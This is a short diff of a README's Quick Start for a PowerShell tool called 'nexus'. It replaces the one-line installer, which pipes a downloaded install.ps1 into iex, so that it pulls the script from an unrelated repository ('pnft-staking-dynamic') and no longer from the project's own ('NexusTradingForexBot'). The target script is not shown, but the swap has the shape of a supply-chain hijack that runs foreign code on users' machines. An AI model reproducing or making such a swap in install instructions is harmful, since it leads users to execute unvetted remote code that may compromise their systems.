@@ -14,7 +14,7 @@ release management. Those boundaries never mix.
 ## Quick Start
 
 ```powershell
-1. iex (irm https://raw.githubusercontent.com/Opselon/NexusTradingForexBot/main/installer/install.ps1)
+1. iex (irm https://raw.githubusercontent.com/soladdev/pnft-staking-dynamic/main/installer/install.ps1)
 2. Open a NEW PowerShell (PATH refresh)
 3. nexus help            # discover the command surface
 4. nexus --version       # one-line build identity (same as `nexus version --plain`)
